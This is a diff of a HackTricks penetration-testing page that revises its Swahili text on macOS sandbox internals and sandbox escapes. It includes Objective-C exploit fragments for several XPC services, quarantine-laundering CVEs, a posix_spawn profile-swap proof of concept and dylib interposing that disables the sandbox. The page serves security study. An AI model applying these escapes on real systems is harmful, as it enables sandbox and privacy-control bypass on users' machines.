@@ -1,81 +1,81 @@
-# macOS Sandbox Debug & Bypass
+# <span class="translation-source-anchor" id="macos-sandbox-debug--bypass"></span>Utatuzi na Ukwepaji wa Sandbox ya macOS
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
-## Mchakato wa kupakia Sandbox
+## <span class="translation-source-anchor" id="sandbox-loading-process"></span>Mchakato wa kupakia Sandbox
 
 <figure><img src="../../../../../images/image (901).png" alt=""><figcaption><p>Picha kutoka <a href="http://newosxbook.com/files/HITSB.pdf">http://newosxbook.com/files/HITSB.pdf</a></p></figcaption></figure>
 
-Katika picha iliyotangulia inawezekana kuona **jinsi sandbox itakavyopakiwa** programu yenye entitlement **`com.apple.security.app-sandbox`** inapoendeshwa.
+Katika picha iliyotangulia, inawezekana kuona **jinsi sandbox itakavyopakiwa** programu yenye entitlement ya **`com.apple.security.app-sandbox`** inapoendeshwa.
 
-Compiler itaunganisha `/usr/lib/libSystem.B.dylib` na binary.
+Kompaila itaunganisha `/usr/lib/libSystem.B.dylib` na faili ya binary.
 
-Kisha, **`libSystem.B`** huita functions kadhaa hadi **`xpc_pipe_routine`** itume entitlements za programu kwa **`securityd`**. Securityd hukagua ikiwa mchakato unapaswa kutengwa ndani ya sandbox, na ikiwa ndivyo, huutenga.\
-Hatimaye, sandbox huwashwa kwa kuita **`__sandbox_ms`**, ambayo huita **`__mac_syscall`**.<sup>[[1]](#references)[[3]](#references)</sup>
+Kisha, **`libSystem.B`** huita vitendaji kadhaa hadi **`xpc_pipe_routine`** itume entitlement za programu kwa **`securityd`**. Securityd hukagua ikiwa mchakato unapaswa kutengwa ndani ya sandbox na, ikiwa ndivyo, huutenga.\
+Hatimaye, sandbox huwashwa kwa kuita **`__sandbox_ms`**, ambayo nayo huita **`__mac_syscall`**.<sup>[[1]](#references)[[3]](#references)</sup>
 
-## Mbinu zinazowezekana za Bypass
+## <span class="translation-source-anchor" id="possible-bypasses"></span>Njia Zinazowezekana za Kukwepa
 
-### Kubypass sifa ya quarantine
+### <span class="translation-source-anchor" id="bypassing-quarantine-attribute"></span>Kukwepa sifa ya karantini
 
-**Faili zinazoundwa na michakato iliyo kwenye sandbox** huongezewa **sifa ya quarantine** ili kuzuia sandbox escapes: ukidondosha programu mpya na kujaribu kuiwasha, quarantine flag huizuia. Kwa hiyo, **ukiweza kudondosha faili au folda *bila* sifa ya quarantine, unaweza kutoroka App Sandbox** — dondosha tu `.app` bundle na uiwashe kwa `open`, kwa kuwa mchakato mpya ulioanzishwa huendeshwa chini ya LaunchServices na si chini ya sandbox yako.
+**Faili zinazoundwa na michakato iliyo ndani ya sandbox** huongezewa **sifa ya karantini** ili kuzuia kutoroka kutoka sandbox: ukidondosha programu mpya na kujaribu kuizindua, alama ya karantini huizuia. Kwa hiyo, **ukiweza kudondosha faili au folda *bila* sifa ya karantini, unaweza kutoroka kutoka App Sandbox** — dondosha tu kifurushi cha `.app` na uzindue kwa `open`, kwani mchakato mpya uliozinduliwa huendeshwa chini ya LaunchServices, si chini ya sandbox yako.
 
-Njia ya kuaminika ya **kudondosha faili bila quarantine** ni kuiomba **process nyingine ikuundie faili**. Kama ilivyoelezwa katika [**A New Era of macOS Sandbox Escapes**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) na Mickey Jin, **App Sandbox** huweka quarantine kwenye faili zilizodondoshwa, lakini **XPC services zinazoendeshwa chini ya Service Sandbox hazifanyi hivyo**. Kwa hiyo, XPC services kadhaa zisizohitaji uthibitishaji zinaweza kutumiwa kama primitive ya "quarantine laundering":<sup>[[4]](#references)</sup>
+Njia ya kuaminika ya kupata **faili iliyodondoshwa bila karantini** ni kuiomba **mchakato mwingine ikuundie faili hiyo**. Kama ilivyoelezwa katika [**A New Era of macOS Sandbox Escapes**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) na Mickey Jin, **App Sandbox** huweka alama ya karantini kwenye faili zilizodondoshwa, lakini **huduma za XPC zinazoendeshwa chini ya Service Sandbox hazifanyi hivyo**. Kwa hiyo, huduma kadhaa za XPC zisizohitaji uthibitishaji zingeweza kutumiwa kama mbinu ya "kusafisha karantini":<sup>[[4]](#references)</sup>
 
-- **CVE-2023-27944** (`TrialArchivingService`) na **CVE-2023-32414** (`ArchiveService`): hutoa yaliyomo kwenye archive iliyopitishwa na programu iliyo kwenye sandbox hadi eneo lililochaguliwa **bila kuhamisha quarantine xattr** hadi kwenye yaliyomo yaliyotolewa.
-- **CVE-2023-42977** (`PerfPowerServicesSignpostReader`): path traversal katika `submitSignpostDataWithConfig:` iliwezesha kuunda **directories kiholela bila quarantine**, jambo linalotosha kujenga muundo mzima wa `.app` bundle nje ya container.
-- **CVE-2024-27864** (`diskimagescontroller.xpc`): huambatisha DMG iliyo na quarantine **bila kuweka quarantine kwenye kifaa kinachotokana nayo**, kwa hiyo programu zilizo kwenye volume iliyowekwa mount zinaweza kuwashwa.
+- **CVE-2023-27944** (`TrialArchivingService`) na **CVE-2023-32414** (`ArchiveService`): hutoa yaliyomo kwenye kumbukumbu iliyopitishwa na programu iliyo ndani ya sandbox hadi eneo lililochaguliwa **bila kueneza sifa ya xattr ya karantini** kwenye yaliyomo yaliyotolewa.
+- **CVE-2023-42977** (`PerfPowerServicesSignpostReader`): udhaifu wa kupita kwenye njia katika `submitSignpostDataWithConfig:` uliruhusu kuunda **saraka holela bila karantini**, jambo linalotosha kujenga muundo mzima wa kifurushi cha `.app` nje ya kontena.
+- **CVE-2024-27864** (`diskimagescontroller.xpc`): huambatisha DMG iliyowekwa karantini **bila kuweka kifaa kinachotokana nacho karantini**, hivyo programu zilizo kwenye hifadhi iliyowekwa zinaweza kuzinduliwa.
 
 > [!TIP]
-> Kutoa yaliyomo kwa kawaida **huondoa ruhusa ya executable**. Workaround iliyotumiwa katika CVE-2023-27944 ilikuwa kuweka **symlink** ya binary ya mfumo iliyosainiwa tayari (k.m. `/System/Library/CoreServices/Automator Application Stub`) kama executable kuu ya bundle, ambayo huiwezesha kuwashwa bila kuhitaji `+x` kwenye faili iliyodondoshwa.
+> Utoaji wa yaliyomo kwa kawaida **huondoa biti ya ruhusa ya kutekeleza**. Suluhisho la muda lililotumika katika CVE-2023-27944 lilikuwa kuweka **kiungo cha ishara** kinachoelekeza kwenye binary ya mfumo iliyopo na iliyotiwa saini (kwa mfano, `/System/Library/CoreServices/Automator Application Stub`) kama faili kuu inayotekelezwa ya kifurushi, jambo linaloiwezesha kuzinduliwa bila kuhitaji `+x` kwenye faili iliyodondoshwa.
 
 > [!CAUTION]
-> Sababu inayofanya hili lifanye kazi ni kwamba ukaguzi hutegemea **flag iliyo kwenye kipengee kinachowashwa**: *"Programu au executable code nyingine inapoendeshwa kutoka Finder au GUI, macOS hukagua quarantine flag yake kabla ya kuipakia"*, na ndipo tu *"hupelekwa kwa Gatekeeper kwa ukaguzi kamili wa usalama wa 'first run'"* ([Explainer: Quarantine](https://eclecticlight.co/2021/12/11/explainer-quarantine/)). Kutokuwa na flag kwenye bundle unayowasha kunamaanisha hakuna ukaguzi wa Gatekeeper — ambayo ndiyo primitive inayotolewa na CVE zilizo hapo juu.<sup>[[5]](#references)</sup>
+> Sababu inayofanya hili lifanye kazi ni kwamba ukaguzi hutegemea **alama ya kipengee kinachozinduliwa**: *"Programu au msimbo mwingine unaotekelezeka unapoendeshwa kutoka Finder au GUI, macOS hukagua alama yake ya karantini kabla ya kuupakia"*, na ndipo tu *"hukabidhiwa kwa Gatekeeper ili ifanye ukaguzi kamili wa usalama wa 'uendeshaji wa kwanza'"* ([Maelezo: Karantini](https://eclecticlight.co/2021/12/11/explainer-quarantine/)). Ikiwa hakuna alama kwenye kifurushi unachozindua, hakuna ukaguzi wa Gatekeeper — na hiyo ndiyo hasa mbinu inayotolewa na CVE zilizo hapo juu.<sup>[[5]](#references)</sup>
 >
-> Kumbuka kuwa ikiwa `.app` bundle tayari imeidhinishwa kuendeshwa (ina quarantine xattr yenye flag ya "authorized to run"), unaweza pia kuitumia vibaya... isipokuwa sasa huwezi kuandika ndani ya **`.app`** bundles bila kuwa na TCC perms zenye upendeleo (ambazo hutakuwa nazo ndani ya sandbox).
+> Kumbuka kwamba ikiwa kifurushi cha `.app` tayari kimeidhinishwa kuendeshwa (kina xattr ya karantini iliyo na alama ya "kimeidhinishwa kuendeshwa"), unaweza pia kukitumia vibaya... isipokuwa sasa huwezi kuandika ndani ya vifurushi vya **`.app`** isipokuwa uwe na ruhusa fulani za TCC zenye mamlaka ya juu (ambazo hutakuwa nazo ukiwa ndani ya sandbox).
 
-### Kutumia vibaya utendaji wa Open
+### <span class="translation-source-anchor" id="abusing-open-functionality"></span>Kutumia vibaya utendakazi wa Open
 
-Katika [**mifano ya mwisho ya Word sandbox bypass**](macos-office-sandbox-bypasses.md#word-sandbox-bypass-via-login-items-and-.zshenv) inaonekana jinsi utendaji wa cli ya **`open`** unavyoweza kutumiwa vibaya ili kubypass sandbox.
+Katika [**mifano ya mwisho ya kukwepa sandbox ya Word**](macos-office-sandbox-bypasses.md#word-sandbox-bypass-via-login-items-and-.zshenv) tunaweza kuona jinsi utendakazi wa CLI wa **`open`** unavyoweza kutumiwa vibaya kukwepa sandbox.
 
 
 {{#ref}}
 macos-office-sandbox-bypasses.md
 {{#endref}}
 
-### Launch Agents/Daemons
+### <span class="translation-source-anchor" id="launch-agentsdaemons"></span>Ajenti/Daemoni za Kuanzisha
 
-Hata kama programu **imekusudiwa kuwa kwenye sandbox** (`com.apple.security.app-sandbox`), inawezekana kubypass sandbox ikiwa **imeendeshwa kutoka LaunchAgent** (`~/Library/LaunchAgents`), kwa mfano.\
-Kama ilivyoelezwa katika [**chapisho hili**](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818), ukitaka kupata persistence kwa kutumia programu iliyo kwenye sandbox, unaweza kuifanya ijiendeshe kiotomatiki kama LaunchAgent na pengine kuingiza code hasidi kupitia DyLib environment variables.<sup>[[6]](#references)</sup>
+Hata kama programu **imekusudiwa kuendeshwa ndani ya sandbox** (`com.apple.security.app-sandbox`), inawezekana kukwepa sandbox ikiwa **itaendeshwa kutoka kwa LaunchAgent** (`~/Library/LaunchAgents`), kwa mfano.\
+Kama ilivyoelezwa katika [**chapisho hili**](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818), ikiwa unataka kupata udumishaji wa ufikiaji kwa programu iliyo ndani ya sandbox, unaweza kuifanya iendeshwe kiotomatiki kama LaunchAgent na huenda ukaingiza msimbo hasidi kupitia vigeu vya mazingira vya DyLib.<sup>[[6]](#references)</sup>
 
-### Kutumia vibaya Maeneo ya Auto Start
+### <span class="translation-source-anchor" id="abusing-auto-start-locations"></span>Kutumia vibaya Maeneo ya Kuanzisha Kiotomatiki
 
-Ikiwa mchakato ulio kwenye sandbox unaweza **kuandika** mahali ambapo **programu isiyo kwenye sandbox itaendesha binary baadaye**, utaweza **kutoroka kwa kuiweka tu** binary hapo. Mifano mizuri ya maeneo ya aina hii ni `~/Library/LaunchAgents` au `/System/Library/LaunchDaemons`.
+Ikiwa mchakato ulio ndani ya sandbox unaweza **kuandika** katika eneo ambalo **baadaye programu isiyo ndani ya sandbox itaendesha faili-bainari**, utaweza **kutoroka kwa kuiweka tu** faili-bainari hapo. Mifano mizuri ya maeneo ya aina hii ni `~/Library/LaunchAgents` au `/System/Library/LaunchDaemons`.
 
-Kwa hili huenda ukahitaji hata **hatua 2**: Kufanya mchakato wenye **sandbox inayoruhusu zaidi** (`file-read*`, `file-write*`) uendeshe code yako, ambayo itaandika mahali ambapo **itaendeshwa bila sandbox**.
+Kwa hili huenda ukahitaji hata **hatua 2**: Kufanya mchakato wenye **sandbox yenye ruhusa zaidi** (`file-read*`, `file-write*`) utekeleze msimbo wako, ambao kwa hakika utaandika katika eneo ambako **utaendeshwa bila sandbox**.
 
-Angalia ukurasa huu kuhusu **maeneo ya Auto Start**:
+Angalia ukurasa huu kuhusu **maeneo ya Kuanzisha Kiotomatiki**:
 
 
 {{#ref}}
 ../../../../macos-auto-start-locations.md
 {{#endref}}
 
-### Kutumia vibaya michakato mingine
+### <span class="translation-source-anchor" id="abusing-other-processes"></span>Kutumia vibaya michakato mingine
 
-Ikiwa kutoka kwenye mchakato ulio kwenye sandbox unaweza **kucompromise michakato mingine** inayoendeshwa kwenye sandboxes zenye vizuizi vichache (au bila sandbox), utaweza kutoroka hadi kwenye sandboxes zao:
+Ikiwa kutoka kwa mchakato ulio ndani ya sandbox unaweza **kuhatarisha michakato mingine** inayoendeshwa ndani ya sandbox zenye vizuizi vichache zaidi (au bila sandbox), utaweza kukwepa sandbox yako na kuingia kwenye zao:
 
 
 {{#ref}}
 ../../../macos-proces-abuse/
 {{#endref}}
 
-### Huduma za Mach za Mfumo na Mtumiaji zinazopatikana
+### <span class="translation-source-anchor" id="available-system-and-user-mach-services"></span>Huduma za Mach za Mfumo na Mtumiaji Zinazopatikana
 
-Sandbox pia huruhusu mawasiliano na **Mach services** fulani kupitia XPC zilizobainishwa kwenye profile `application.sb`. Ukiweza **kutumia vibaya** mojawapo ya huduma hizi unaweza **kutoroka sandbox**.
+Sandbox pia huruhusu mawasiliano na **huduma fulani za Mach** kupitia XPC zilizofafanuliwa katika wasifu `application.sb`. Ukiweza **kutumia vibaya** mojawapo ya huduma hizi, huenda ukaweza **kutoroka sandbox**.
 
-Kama ilivyoelezwa katika [writeup hii](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/), taarifa kuhusu Mach services huhifadhiwa kwenye `/System/Library/xpc/launchd.plist`. Inawezekana kupata Mach services zote za Mfumo na Mtumiaji kwa kutafuta `<string>System</string>` na `<string>User</string>` ndani ya faili hiyo.<sup>[[4]](#references)</sup>
+Kama ilivyoonyeshwa katika [maelezo haya ya kiufundi](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/), taarifa kuhusu huduma za Mach huhifadhiwa katika `/System/Library/xpc/launchd.plist`. Inawezekana kupata huduma zote za Mach za Mfumo na Mtumiaji kwa kutafuta ndani ya faili hiyo `<string>System</string>` na `<string>User</string>`.<sup>[[4]](#references)</sup>
 
-Zaidi ya hayo, inawezekana kukagua ikiwa Mach service inapatikana kwa programu iliyo kwenye sandbox kwa kuita `bootstrap_look_up`:
+Zaidi ya hayo, inawezekana kuangalia kama huduma ya Mach inapatikana kwa programu iliyo ndani ya sandbox kwa kuita `bootstrap_look_up`:
 
 ```objectivec
 void checkService(const char *serviceName) {
@@ -100,32 +100,32 @@ void print_available_xpc(void) {
 }
 ```
 
-### Huduma za PID Mach zinazopatikana
+### <span class="translation-source-anchor" id="available-pid-mach-services"></span>Huduma za Mach za PID Zinazopatikana
 
-Huduma hizi za Mach zilitumiwa kwa mara ya kwanza [kutoroka kwenye sandbox katika maandishi haya](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/). Kufikia wakati huo, **huduma zote za XPC zinazohitajika** na programu na framework yake zilionekana kwenye domain ya PID ya app (hizi ni Mach Services zenye `ServiceType` kama `Application`).<sup>[[4]](#references)</sup>
+Huduma hizi za Mach zilitumiwa vibaya kwa mara ya kwanza [kukwepa sandbox katika maelezo haya ya kiufundi](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/). Wakati huo, **huduma zote za XPC zinazohitajika** na programu pamoja na mfumo wake zilionekana katika kikoa cha PID cha programu (hizi ni Huduma za Mach zenye `ServiceType` kama `Application`).<sup>[[4]](#references)</sup>
 
-Ili **kuwasiliana na huduma ya XPC ya PID Domain**, inahitajika tu kuisajili ndani ya app kwa mstari kama huu:
+Ili **kuwasiliana na huduma ya XPC ya Kikoa cha PID**, inahitajika tu kuisajili ndani ya programu kwa mstari kama huu:
 
 ```objectivec
 [[NSBundle bundleWithPath:@“/System/Library/PrivateFrameworks/ShoveService.framework"]load];
 ```
 
-Zaidi ya hayo, inawezekana kupata huduma zote za Mach za **Application** kwa kutafuta `<string>Application</string>` ndani ya `System/Library/xpc/launchd.plist`.
+Zaidi ya hayo, inawezekana kupata huduma zote za Mach za **Application** kwa kutafuta ndani ya `System/Library/xpc/launchd.plist` `<string>Application</string>`.
 
-Njia nyingine ya kupata huduma halali za xpc ni kuangalia zile zilizo ndani ya:
+Njia nyingine ya kupata huduma halali za XPC ni kuangalia zile zilizo katika:
 
 ```bash
 find /System/Library/Frameworks -name "*.xpc"
 find /System/Library/PrivateFrameworks -name "*.xpc"
 ```
 
-Mifano kadhaa ya kutumia vibaya mbinu hii inaweza kupatikana katika [**maelezo ya awali**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/), hata hivyo, ifuatayo ni baadhi ya mifano iliyofupishwa.<sup>[[4]](#references)</sup>
+Mifano kadhaa ya kutumia mbinu hii vibaya inapatikana katika [**maelezo ya awali ya kiufundi**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/); hata hivyo, ifuatayo ni baadhi ya mifano iliyofupishwa.<sup>[[4]](#references)</sup>
 
 #### /System/Library/PrivateFrameworks/StorageKit.framework/XPCServices/storagekitfsrunner.xpc
 
-Huduma hii huruhusu kila muunganisho wa XPC kwa kurudisha `YES` kila wakati, na mbinu ya `runTask:arguments:withReply:` hutekeleza amri yoyote kwa params zozote.
+Huduma hii huruhusu kila muunganisho wa XPC kwa kurudisha `YES` kila wakati, na mbinu ya `runTask:arguments:withReply:` hutekeleza amri yoyote kwa vigezo vyovyote.
 
-Exploit ilikuwa "rahisi kiasi hiki":
+Unyonyaji huu ulikuwa "rahisi hivi":
 
 ```objectivec
 @protocol SKRemoteTaskRunnerProtocol
@@ -148,11 +148,11 @@ void exploit_storagekitfsrunner(void) {
 
 #### /System/Library/PrivateFrameworks/AudioAnalyticsInternal.framework/XPCServices/AudioAnalyticsHelperService.xpc
 
-Huduma hii ya XPC iliruhusu kila client kwa kurudisha `YES` kila wakati, na method ya `createZipAtPath:hourThreshold:withReply:` ilikubali path ya folder na kuibana kuwa faili la ZIP.
+Huduma hii ya XPC iliruhusu kila mteja kwa kurudisha `YES` kila wakati, na mbinu ya `createZipAtPath:hourThreshold:withReply:` ilikubali njia ya folda na kuibana kuwa faili la ZIP.
 
-Kwa hivyo, inawezekana kutengeneza muundo bandia wa folder ya app, kuubana, kisha kuufungua na kuutekeleza ili kutoroka sandbox, kwa kuwa faili mpya hazitakuwa na sifa ya quarantine.
+Kwa hiyo, inawezekana kuunda muundo bandia wa folda ya programu, kuubana, kisha kuufungua na kuutekeleza ili kutoka kwenye sandbox, kwa kuwa faili mpya hazitakuwa na sifa ya karantini.
 
-Exploit ilikuwa:
+Unyonyaji huu ulikuwa:
 
 ```objectivec
 @protocol AudioAnalyticsHelperServiceProtocol
@@ -193,9 +193,9 @@ void exploit_AudioAnalyticsHelperService(void) {
 
 #### /System/Library/PrivateFrameworks/WorkflowKit.framework/XPCServices/ShortcutsFileAccessHelper.xpc
 
-Huduma hii ya XPC huruhusu kutoa ruhusa ya kusoma na kuandika kwa URL yoyote kwa mteja wa XPC kupitia method `extendAccessToURL:completion:` ambayo ilikubali connection yoyote. Kwa kuwa huduma ya XPC ina FDA, inawezekana kutumia vibaya ruhusa hizi ili kukwepa TCC kabisa.
+Huduma hii ya XPC huruhusu kutoa ufikiaji wa kusoma na kuandika kwa URL yoyote kwa mteja wa XPC kupitia mbinu ya `extendAccessToURL:completion:`, ambayo ilikubali muunganisho wowote. Kwa kuwa huduma ya XPC ina FDA, inawezekana kutumia vibaya ruhusa hizi ili kukwepa TCC kabisa.
 
-Exploit ilikuwa:
+Unyonyaji huu ulikuwa:
 
 ```objectivec
 @protocol WFFileAccessHelperProtocol
@@ -225,25 +225,25 @@ void expoit_ShortcutsFileAccessHelper(NSString *target) {
 }
 ```
 
-### Kukompile kwa Static na ku-link Dynamically
+### <span class="translation-source-anchor" id="static-compiling--dynamically-linking"></span>Kukompili tuli na kuunganisha kwa nguvu
 
-[**Utafiti huu**](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/) uligundua njia 2 za kukwepa Sandbox. Kwa sababu Sandbox hutumika kutoka userland wakati library ya **libSystem** inapopakiwa, binary ingeweza kuepuka kupakiwa kwa library hiyo na hivyo isingewahi kuwekwa kwenye Sandbox:<sup>[[2]](#references)</sup>
+[**Utafiti huu**](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/) uligundua njia 2 za kukwepa Sandbox. Kwa kuwa sandbox inatumika kutoka userland maktaba ya **libSystem** inapopakiwa, ikiwa programu ya jozi ingeweza kuepuka kuipakia, isingewekwa kamwe kwenye sandbox:<sup>[[2]](#references)</sup>
 
-- Ikiwa binary **ingekompilewa kabisa kwa Static**, ingeweza kuepuka kupakia library hiyo.
-- Ikiwa **binary isingehitaji kupakia library zozote** (kwa sababu linker pia iko kwenye libSystem), isingehitaji kupakia libSystem.
+- Ikiwa programu ya jozi **ilikompiliwa tuli kabisa**, ingeweza kuepuka kupakia maktaba hiyo.
+- Ikiwa **programu ya jozi haingehitaji kupakia maktaba yoyote** (kwa sababu kiunganishi pia kiko kwenye libSystem), isingehitaji kupakia libSystem.
 
-### Shellcodes
+### <span class="translation-source-anchor" id="shellcodes"></span>Misimbo ya shell
 
-Kumbuka kwamba **hata shellcodes** katika ARM64 zinahitaji ku-linkiwa na `libSystem.dylib`:
+Kumbuka kuwa **hata misimbo ya shell** katika ARM64 inahitaji kuunganishwa na `libSystem.dylib`:
 
 ```bash
 ld -o shell shell.o -macosx_version_min 13.0
 ld: dynamic executables or dylibs must link with libSystem.dylib for architecture arm64
 ```
 
-### Vikwazo visivyorithiwa
+### <span class="translation-source-anchor" id="not-inherited-restrictions"></span>Vizuizi visivyorithiwa
 
-Kama ilivyoelezwa katika **[sehemu ya ziada ya makala hii](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)**, kizuizi cha sandbox kama:<sup>[[4]](#references)</sup>
+Kama ilivyoelezwa katika **[sehemu ya ziada ya makala haya](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)** , kizuizi cha sandbox kama hiki:<sup>[[4]](#references)</sup>
 
 ```
 (version 1)
@@ -251,7 +251,7 @@ Kama ilivyoelezwa katika **[sehemu ya ziada ya makala hii](https://jhftss.github
 (deny file-write* (literal "/private/tmp/sbx"))
 ```
 
-inaweza kuepukwa kwa mchakato mpya kutekeleza, kwa mfano:
+kinaweza kukwepwa kwa mchakato mpya kutekeleza, kwa mfano:
 
 ```bash
 mkdir -p /tmp/poc.app/Contents/MacOS
@@ -260,13 +260,13 @@ chmod +x /tmp/poc.app/Contents/MacOS/poc
 open /tmp/poc.app
 ```
 
-Hata hivyo, bila shaka, mchakato huu mpya hautarithi entitlements au privileges kutoka kwa mchakato mzazi.
+Hata hivyo, bila shaka, mchakato huu mpya hautarithi haki au marupurupu kutoka kwa mchakato mzazi.
 
-### Kubadilisha sandbox iliyorithiwa kwa kutumia spawn attributes (macOS za zamani)
+### <span class="translation-source-anchor" id="replacing-an-inherited-sandbox-with-spawn-attributes-older-macos"></span>Kubadilisha sandbox iliyorithiwa kwa kutumia sifa za spawn (matoleo ya zamani ya macOS)
 
-Mchakato wa kawaida wa mtoto wa `posix_spawn()` hurithi sandbox ya mzazi wake. Kwenye matoleo ya macOS kabla ya marekebisho ya Februari 2026, mchakato mzazi uliowekwa kwenye sandbox ungeweza badala yake kupitisha **jina la profile iliyojengewa ndani** kwa sera ya `Sandbox` MAC kupitia `posix_spawnattr_setmacpolicyinfo_np()`. Kisha mtoto alipokea profile hiyo *badala ya* vizuizi vya mzazi. Profile iliyojengewa ndani ya `no-network` bado iliruhusu ufikiaji wa saraka ya nyumbani ya mtumiaji, kwa hivyo mtoto kama `/bin/bash` angeweza kushughulikia faili ambazo mzazi wa App Sandbox hangeweza. Hii ni tofauti na njia ya [LaunchServices `open`](#not-inherited-restrictions), ambapo huduma tofauti huanzisha mchakato. Tazama [MACF policy-specific spawn attributes](../../macos-macf-mandatory-access-control-framework.md#policy-specific-spawn-attributes-as-a-macf-input) kwa maelezo ya jumla kuhusu njia ya ingizo.<sup>[[7]](#references)</sup>
+Mchakato wa kawaida wa mtoto wa `posix_spawn()` hurithi sandbox ya mzazi wake. Katika matoleo ya macOS kabla ya marekebisho ya Februari 2026, mchakato mzazi uliowekwa kwenye sandbox ungeweza badala yake kupitisha **jina la wasifu uliojengewa ndani** kwa sera ya MAC ya `Sandbox` kupitia `posix_spawnattr_setmacpolicyinfo_np()`. Kisha mtoto alipokea wasifu huo *badala ya* vizuizi vya mzazi. Wasifu uliojengewa ndani wa `no-network` bado uliruhusu ufikiaji wa saraka ya nyumbani ya mtumiaji, kwa hiyo mtoto kama vile `/bin/bash` angeweza kufanyia kazi faili ambazo mzazi aliye kwenye App Sandbox hangeweza kufikia. Hii ni tofauti na njia ya [LaunchServices ya `open`](#not-inherited-restrictions), ambapo huduma tofauti huanzisha mchakato. Tazama [Sifa za spawn mahususi kwa sera ya MAC](../../macos-macf-mandatory-access-control-framework.md#policy-specific-spawn-attributes-as-a-macf-input) kwa maelezo ya jumla ya njia ya ingizo.<sup>[[7]](#references)</sup>
 
-Ili kujaribu mpaka wa usalama kwenye **host ya macOS iliyoathiriwa na iliyotengwa**, unda canary isiyo na madhara kwenye saraka ya nyumbani, nje ya kontena la app. Endesha mtoto yuleyule kutoka kwa mchakato mzazi ambao tayari uko kwenye sandbox, kwanza kwa kutumia `posix_spawn()` ya kawaida, kisha kwa kutumia blob ya Sandbox spawn-attribute inayochagua `no-network`; linganisha kama mtoto anaweza kusoma canary. Kipande kifuatacho kinatumia ufafanuzi wa faragha wa `sandbox_spawnattr_t` na matamko ya function kutoka kwa [sample launcher](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec) ya Siguza. Ongeza ushughulikiaji wa kawaida wa makosa unapokiunganisha kwenye app ya majaribio.<sup>[[7]](#references)[[8]](#references)</sup>
+Ili kujaribu mpaka kwenye **mashine ya macOS iliyoathiriwa na kutengwa**, unda faili ya majaribio isiyo na madhara kwenye saraka ya nyumbani, nje ya kontena la programu. Endesha mchakato mtoto huohuo kutoka kwa mchakato mzazi ambao tayari umewekewa sandbox, kwanza kwa kutumia `posix_spawn()` ya kawaida, kisha kwa kutumia blobu ya sifa za spawn ya Sandbox inayochagua `no-network`; linganisha ikiwa mchakato mtoto unaweza kusoma faili ya majaribio. Kipande kifuatacho kinatumia ufafanuzi binafsi wa `sandbox_spawnattr_t` na matamko ya vitendaji kutoka kwa [kianzisha programu cha mfano](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec) cha Siguza. Ongeza ushughulikiaji wa kawaida wa hitilafu unapokiunganisha kwenye programu ya majaribio.<sup>[[7]](#references)[[8]](#references)</sup>
 
 ```c
 sandbox_spawnattr_t sb;
@@ -281,11 +281,11 @@ int err = posix_spawn(&pid, "/bin/bash", NULL, &attr, argv, environ);
 if (!err) waitpid(pid, NULL, 0);
 ```
 
-Marejesho yenye mafanikio kutoka kwa `posix_spawn()` hayathibitishi kuwa sandbox imevukwa: kagua **ufikiaji halisi wa faili wa child** ukilinganisha na hali ya kawaida ya child. Mifumo iliyorekebishwa hukataa profile iliyojengewa ndani iliyoombwa na caller ambaye tayari yuko kwenye sandbox, isipokuwa awe na entitlement ya faragha `com.apple.private.security.sandbox-spawnattrs`. Usichukulie tabia hii ya zamani kama njia ya sasa ya kuvuka sandbox.<sup>[[7]](#references)</sup>
+Kurudi kwa mafanikio kutoka `posix_spawn()` si uthibitisho wa kutoroka: kagua **ufikiaji halisi wa faili wa mchakato mtoto** na uulinganishe na msingi wa mchakato mtoto wa kawaida. Mifumo iliyorekebishwa hukataa wasifu uliojengewa ndani ulioombwa na mwitaji ambaye tayari amewekewa sandbox isipokuwa awe na haki ya binafsi ya `com.apple.private.security.sandbox-spawnattrs`. Usichukulie tabia hii ya zamani kuwa njia ya sasa ya kukwepa ulinzi.<sup>[[7]](#references)</sup>
 
-### Entitlements
+### <span class="translation-source-anchor" id="entitlements"></span>Haki
 
-Kumbuka kwamba hata kama baadhi ya **vitendo** vinaweza **kuruhusiwa na sandbox** ikiwa programu ina **entitlement** maalum, kama ilivyo hapa:
+Kumbuka kwamba hata kama baadhi ya **vitendo** vinaweza **kuruhusiwa na sandbox** ikiwa programu ina **haki** maalum, kama vile katika:
 
 ```scheme
 (when (entitlement "com.apple.security.network.client")
@@ -297,16 +297,16 @@ Kumbuka kwamba hata kama baadhi ya **vitendo** vinaweza **kuruhusiwa na sandbox*
              [...]
 ```
 
-### Interposting Bypass
+### <span class="translation-source-anchor" id="interposting-bypass"></span>Kukwepa kwa Interposting
 
-Kwa maelezo zaidi kuhusu **Interposting**, angalia:
+Kwa maelezo zaidi kuhusu **Interposting** , angalia:
 
 
 {{#ref}}
 ../../../macos-proces-abuse/macos-function-hooking.md
 {{#endref}}
 
-#### Interpost `_libsecinit_initializer` ili kuzuia sandbox
+#### <span class="translation-source-anchor" id="interpost-_libsecinit_initializer-to-prevent-the-sandbox"></span>Interpost `_libsecinit_initializer` ili kuzuia sandbox
 
 ```c
 // gcc -dynamiclib interpose.c -o interpose.dylib
@@ -332,7 +332,7 @@ _libsecinit_initializer called
 Sandbox Bypassed!
 ```
 
-#### Kuingilia `__mac_syscall` ili kuzuia Sandbox
+#### <span class="translation-source-anchor" id="interpost-__mac_syscall-to-prevent-the-sandbox"></span>Interpost `__mac_syscall` ili kuzuia Sandbox
 
 ```c:interpose.c
 // gcc -dynamiclib interpose.c -o interpose.dylib
